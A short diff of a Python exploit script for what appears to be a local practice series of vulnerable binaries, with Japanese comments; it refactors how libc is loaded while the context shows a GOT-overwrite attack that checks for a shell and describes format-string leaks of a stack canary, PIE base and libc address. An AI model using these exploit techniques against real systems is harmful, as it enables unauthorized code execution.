@@ -5,7 +5,7 @@ from .common import *  # noqa: F401,F403
 def _attack(binary_name: str) -> bool:
     """`binary_name` に GOT 書き換えを撃ち、「uid= が出たか（＝シェルが取れたか）」を返す。"""
     elf = ELF(f"./{binary_name}", checksec=False)
-    libc = ELF(LIBC_PATH, checksec=False)
+    libc = libc_elf()
     # %45$p が指すのは common.LIBC_RET_OFF と同じ戻り先（実測で同値）。定数は1か所に置く。
     LIBC_OFF = LIBC_RET_OFF
 
@@ -59,7 +59,7 @@ def run_level15() -> bool:
     リークは3つ。%41$p が canary、%43$p が main+0xc（PIE）、%45$p が libc の戻り先。
     """
     elf = ELF("./hello_aarch64_fmt_lazy", checksec=False)
-    libc = ELF(LIBC_PATH, checksec=False)
+    libc = libc_elf()
     # %45$p が指すのは common.LIBC_RET_OFF と同じ戻り先（実測で同値）。定数は1か所に置く。
     LIBC_OFF = LIBC_RET_OFF
 
